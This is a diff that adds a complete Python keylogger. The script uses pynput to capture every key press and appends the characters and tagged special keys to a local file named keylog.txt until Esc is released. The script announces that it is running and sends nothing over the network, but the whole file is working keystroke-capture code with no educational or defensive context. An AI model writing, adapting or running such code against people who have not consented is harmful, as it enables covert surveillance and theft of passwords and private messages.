@@ -1,0 +1,47 @@
+import pynput
+from pynput.keyboard import Key, Listener
+
+log_file = "keylog.txt"
+special_keys_map = {
+    Key.space: " ",
+    Key.enter: "\n",
+    Key.tab: "[TAB]",
+    Key.backspace: "[BACKSPACE]",
+    Key.shift: "[SHIFT]",
+    Key.ctrl: "[CTRL]",
+    Key.alt: "[ALT]",
+    Key.esc: "[ESC]"
+}
+
+def on_press(key):
+    """
+    This function is called when a key is pressed.
+    It writes the key to the log file.
+    """
+    try:
+        # Check if the pressed key is a character key
+        if hasattr(key, 'char') and key.char is not None:
+            with open(log_file, "a") as f:
+                f.write(key.char)
+        # Handle special keys
+        else:
+            key_name = special_keys_map.get(key, f'[{key.name.upper()}]')
+            with open(log_file, "a") as f:
+                f.write(key_name)
+    except Exception as e:
+        print(f"An error occurred: {e}")
+
+def on_release(key):
+    """
+    This function is called when a key is released.
+    It provides a way to stop the keylogger.
+    """
+    # Stop listener if the Escape key is released
+    if key == Key.esc:
+        print("\nKeylogger stopped.")
+        return False
+
+# Setup and start the keyboard listener
+print("Keylogger started. Press 'ESC' to stop.")
+with Listener(on_press=on_press, on_release=on_release) as listener:
+    listener.join()
